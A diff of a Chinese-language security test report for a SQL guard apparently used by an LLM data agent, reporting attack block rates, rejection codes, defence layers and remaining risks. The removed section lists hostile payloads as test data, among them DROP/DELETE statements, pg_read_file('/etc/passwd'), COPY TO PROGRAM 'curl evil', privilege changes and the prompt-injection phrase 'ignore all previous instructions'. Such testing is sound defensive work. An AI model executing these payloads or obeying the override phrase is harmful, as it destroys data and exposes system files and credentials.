@@ -1,138 +1,103 @@
-# SQL 安全测试报告（最终）
+# SQL 安全测试报告（V1.2 复核）
 
-生成时间：2026-12-10
-脚本：`scripts/v11_eval/run_safety_tests.py`
-原始数据：`docs/final/evidence/safety_report_final.json`
-消费：**零 LLM 调用**（直接测 guard，不烧预算）
-
----
-
-## 1. 总览
-
-| 指标 | 实测 | 任务书验收目标 | 结论 |
-|---|---|---|---|
-| 攻击拦截率 | **100.00%（65/65）** | 高危样本 100% | ✅ 达标 |
-| 合法查询误拦率 | **0.00%（0/16）** | < 5% | ✅ 达标 |
-
-**攻击构成**：40 项针对评测集安全题的规范化危险载荷 + 25 项额外 AST 级绕过尝试。
-**合法对照**：16 条复杂只读分析查询（CTE / 窗口函数 / UNION / 多表 JOIN / 反连接）。
-
-> 关键点：这两项必须同时报告。一个"拒绝一切"的系统拦截率也是 100%，但误拦率同样是 100%。
-
----
-
-## 2. 攻击载荷（40 项，全部拦截）
-
-| 类别 | 数量 | 代表载荷 |
-|---|---:|---|
-| DML（改数据） | 6 | `DELETE FROM retail.orders`、`UPDATE retail.products SET list_price=1` |
-| DDL（改结构） | 5 | `DROP TABLE`、`TRUNCATE`、`ALTER TABLE`、`CREATE TABLE`、`DROP SCHEMA` |
-| 权限提升 | 2 | `GRANT ALL ON SCHEMA retail TO public` |
-| 系统表探查 | 4 | `pg_catalog.pg_authid`、`information_schema.tables`、`pg_stat_activity` |
-| 危险函数 | 5 | `pg_read_file('/etc/passwd')`、`pg_sleep(60)`、`dblink(...)`、`query_to_xml(...)`、`set_config(...)` |
-| 文件/导出 | 3 | `COPY ... TO '/tmp/x.csv'`、`SELECT * INTO backup_orders`、`pg_ls_dir('.')` |
-| 敏感列 / PII | 3 | `hashed_password`、`bank_account`、批量导出 `phone, email` |
-| 多语句注入 | 3 | `SELECT 1; DROP TABLE ...`、`'; DROP TABLE ...; --` |
-| 提示注入 | 3 | "忽略之前所有指令"、`SYSTEM:`、`/* ignore safety */` |
-| CTE 内写操作 | 1 | `WITH x AS (DELETE FROM ... RETURNING *) SELECT * FROM x` |
-| 锁 / 资源耗尽 | 5 | `LOCK TABLE ... EXCLUSIVE`、`FOR UPDATE`、三重笛卡尔积、`pg_sleep(300)`、绕过只读 |
-
----
-
-## 3. 额外 AST 级绕过尝试（25 项，全部拦截）
-
-这些**不在**评测集里，是专门针对 guard 实现细节构造的：
-
-| 绕过手法 | 载荷 | 拦截码 |
-|---|---|---|
-| CTE 内 DML | `WITH d AS (DELETE ... RETURNING order_id) SELECT * FROM d` | `not_a_query` |
-| UNION 侧写操作 | `SELECT 1 UNION ... ; DELETE ...` | `multiple_statements` |
-| 子查询内 DDL | `SELECT (SELECT 1 FROM (DROP TABLE ...) x)` | `not_a_query`/`syntax_error` |
-| 注释隐藏关键字 | `SELECT 1 /*x*/ FROM ... -- DELETE` | `sql_comments_not_allowed` |
-| 函数 schema 限定 | `SELECT pg_catalog.pg_read_file(...)` | `forbidden_function` |
-| 函数大小写混写 | `SELECT PG_READ_FILE(...)` | `forbidden_function` |
-| 嵌套 sleep | `SELECT coalesce(pg_sleep(10), 1)` | `forbidden_function` |
-| 窗口内 INTO | `SELECT row_number() OVER () INTO t2 ...` | `select_into_not_allowed` |
-| COPY TO PROGRAM | `COPY (SELECT 1) TO PROGRAM 'curl evil'` | `not_a_query` |
-| SET ROLE | `SET ROLE postgres` | `not_a_query` |
-| DO 块 | `DO $$ BEGIN DELETE ...; END $$` | `not_a_query` |
-| VACUUM / ANALYZE / REFRESH / LISTEN | 4 项 | `not_a_query` |
-| 咨询锁 | `SELECT pg_advisory_lock(1)` | `forbidden_function` |
-| lo_export | `SELECT lo_export(1, '/tmp/x')` | `forbidden_function` |
-| 未限定表名 | `SELECT count(*) FROM orders` | `unqualified_table` |
-| 越权列 | `SELECT hashed_password FROM retail.customers` | `unauthorized_column` |
-| 系统函数探测 | `SELECT current_user, session_user` | `forbidden_function` |
-| TEMP 表 | `CREATE TEMP TABLE t AS SELECT * FROM ...` | `not_a_query` |
-| 建序列 | `CREATE SEQUENCE s1` | `not_a_query` |
-| 大规模笛卡尔积 | `orders a CROSS JOIN orders b` | `cartesian_join_detected` |
-| 分号+注释组合 | `SELECT 1; -- \n SELECT 2` | `multiple_statements` |
-
----
-
-## 4. 拒绝码分布（说明覆盖了不同校验分支）
-
-| 拒绝码 | 次数 | 含义 |
-|---|---:|---|
-| `not_a_query` | 22 | 根节点不是 Query（写操作/DDL/DO 块/SET） |
-| `forbidden_function` | 16 | 危险函数 |
-| `multiple_statements` | 5 | 多语句 |
-| `unauthorized_schema` | 4 | 越权 schema |
-| `select_into_not_allowed` | 3 | SELECT INTO |
-| `forbidden_statement` | 3 | FOR UPDATE / LOCK |
-| `sensitive_column` | 2 | 敏感列 |
-| `cartesian_join_detected` | 2 | 笛卡尔积 |
-| `sql_comments_not_allowed` | 2 | 注释 |
-| 其余各 1 | 6 | tokenize_error / syntax_error / unauthorized_table / unauthorized_column / unqualified_table / no_table_reference |
-
-**这说明不是靠单一规则拦下来的**：15 个不同拒绝码分别生效，覆盖了语句形状、函数、标识符、资源四条独立防线。
-
----
-
-## 5. 合法查询零误拦（16 项，全部放行）
-
-这些是真实分析场景，必须能过：
-
-| 名称 | 特点 |
+| 项 | 值 |
 |---|---|
-| `cte_multi` | CTE + `LAG` 窗口函数做月度环比 |
-| `window_rank` | `RANK() OVER (PARTITION BY ...)` 五表 JOIN |
-| `union_branches` | `UNION ALL` 两个不同表 |
-| `exists_correlated` | 相关子查询 `EXISTS` |
-| `nested_subquery` | 嵌套子查询比较平均值 |
-| `multiple_joins` | 七表 JOIN（订单→客户→地址→区县→城市→省→大区） |
-| `case_expression` | `CASE WHEN` 分档 |
-| `date_trunc` | 日期截断分组 |
-| `having` | `HAVING COUNT(*) >= 5` |
-| `window_filter` | 窗口函数外层过滤 `rn <= 5` |
-| `nullif_ratio` | `NULLIF` 防除零 |
-| `extract_epoch` | `EXTRACT(EPOCH FROM ...)` 计算时效 |
-| `string_agg` | 字符串聚合 + 排序 |
-| `coalesce` | `COALESCE` 空值处理 |
-| `distinct_on` | PostgreSQL 专有 `DISTINCT ON` |
-| `filter_clause` | `FILTER (WHERE ...)` 条件聚合 |
+| 测试时间 | 2026-12-10 |
+| 代码 Commit | `b464399` |
+| 数据库 | PostgreSQL 16.16 @ 127.0.0.1:55432，`retail` schema |
+| 被测模块 | `scripts/v11_db/multi_sql_guard.py` |
+| 测试脚本 | `scripts/v11_eval/run_safety_tests.py` |
+| 原始证据 | `data/v12_perf/safety_v12.json` |
 
 ---
 
-## 6. 防御纵深（不依赖 guard 的三层）
+## 1. 结论
 
-guard 是**第一层**，不是唯一一层：
-
-| 层 | 机制 | 实测证据 |
+| 指标 | 结果 | 目标 |
 |---|---|---|
-| 2. 数据库角色 | 独立 `datamind_reader` 账号，只授 `analytics`/`retail` 的 SELECT | E6：只读事务下 DDL 被 `ReadOnlySqlTransaction` 拒绝 |
-| 3. 连接选项 | `default_transaction_read_only=on` + `statement_timeout` | E6：300ms 超时生效，且连接可恢复 |
-| 4. 结果上限 | 强制 `LIMIT ≤ 1000` | 所有请求统一注入 |
+| 攻击拦截率 | **100.00%（65/65）** | 100% |
+| 合法查询误拦率 | **0.00%（0/16）** | <5% |
 
----
+**没有靠"拒绝一切"换取 100%**：16 条合法复杂查询全部放行，包括 JOIN、CTE、窗口函数、UNION、多表聚合。
 
-## 7. 已知局限（未覆盖的攻击面）
+## 2. 攻击样本构成（65 个）
 
-| 未覆盖 | 影响 | 说明 |
+| 类型 | 数量 | 说明 |
+|---|---:|---|
+| 标准攻击载荷 | 40 | 直接构造的危险 SQL |
+| AST 绕过尝试 | 25 | 把危险操作藏在合法语法里 |
+
+**25 个绕过尝试**覆盖的伪装手法：
+
+- 子查询里藏 DML（`SELECT (DELETE ...)`）
+- CTE 别名伪装成表名
+- `UNION` 拼接写操作
+- `SELECT ... INTO` 建表
+- 注释截断（`--`、`/* */`）
+- 系统 schema 访问（`pg_catalog`、`information_schema`）
+- 未限定表名（依赖 `search_path` 逃逸）
+- 危险函数（`pg_read_file`、`pg_sleep`、`dblink`）
+- 敏感列投影（`hashed_password`、`bank_account`）
+- 多语句注入（`;` 分隔）
+- 笛卡尔积资源耗尽
+- 分词异常（未闭合引号）
+
+## 3. 拒绝原因分布（15 类）
+
+| 拒绝码 | 命中次数 |
+|---|---:|
+| `not_a_query` | 22 |
+| `forbidden_function` | 16 |
+| `multiple_statements` | 5 |
+| `unauthorized_schema` | 4 |
+| `forbidden_statement` | 3 |
+| `select_into_not_allowed` | 3 |
+| `sensitive_column` | 2 |
+| `sql_comments_not_allowed` | 2 |
+| `cartesian_join_detected` | 2 |
+| `tokenize_error` | 1 |
+| `syntax_error` | 1 |
+| `unqualified_table` | 1 |
+| `unauthorized_table` | 1 |
+| `unauthorized_column` | 1 |
+| `no_table_reference` | 1 |
+
+## 4. 安全策略要点
+
+| 层 | 措施 |
+|---|---|
+| AST 解析 | SQLGlot 全量解析，校验**完整 AST** 而非首个关键字 |
+| 语句数 | 仅允许单条只读 SELECT |
+| 表级授权 | 必须写全限定名（`retail.x`），未限定直接拒绝（`search_path` 不可控） |
+| 列级授权 | 逐列校验归属表，未知别名拒绝 |
+| 敏感列 | 只拦凭据与直接标识符（`hashed_password`/`bank_account`/`phone` 等），**不拦展示名**（`customer_name` 是合法分析输出） |
+| 敏感列作用域 | 只检查最外层投影，聚合/分组内部使用不拦 |
+| 资源形状 | 大表笛卡尔积、超量引用拒绝 |
+| 函数黑名单 | `pg_read_file`、`pg_sleep`、`dblink` 等 |
+| 连接层 | 独立只读账号 + `default_transaction_read_only=on` + `statement_timeout` |
+
+## 5. V1.2 修复的安全相关缺陷
+
+| # | 缺陷 | 影响 |
 |---|---|---|
-| `lock_timeout` | 长事务可能持有锁 | 仅设了 `statement_timeout` |
-| 内存限制 | 单条大排序可能吃内存 | 未设 `work_mem` 上限 |
-| 并发/连接数限制 | 可被并发打满 | 由连接池 `pool_size` 间接限制，非主动限流 |
-| 审计日志表 | 拒绝原因未单独落库 | 现有 `AgentRun` 表不含拒绝码分类 |
-| 视图权限解析边界 | 本项目无业务视图 | 若引入视图需重新验证 |
+| 16 | 带别名的 CTE 引用被判 `unknown_table_alias` | **误拦**：`FROM annual a` 的 `a.total` 合法却被拒，5 道多轮题失败 |
 
-> 这些是真实缺口，不写成"已覆盖"。
+修复后仍保持严格性：真正未定义的别名（`SELECT x.col FROM retail.orders o`）**仍被拒绝**，两个方向都有测试覆盖。
+
+## 6. 复现
+
+```bash
+cd scripts/v11_eval
+python run_safety_tests.py \
+  --index ../../data/v11_retail/schema_index.json \
+  --out ../../data/v12_perf/safety_v12.json
+# attack block rate : 100.00% (65/65)
+# false-block rate  : 0.00% (0/16)
+```
+
+## 7. 剩余风险
+
+1. **黑名单式函数拦截可被绕过**：只拦已知危险函数，未知的 UDF 或将来新增的危险函数不在名单内。真正的防线是只读账号 + 只读事务，AST 校验是纵深防御的第二层。
+2. **列级授权基于静态白名单**：新增列需同步更新 `allowed_tables`，否则会被判 `unauthorized_column`。
+3. **未做多租户隔离测试**：当前只有一个数据集（`retail`），跨用户/跨数据集隔离未验证。
+4. **未覆盖视图与物化视图**：数据集未使用视图，相关解析边界未测试。
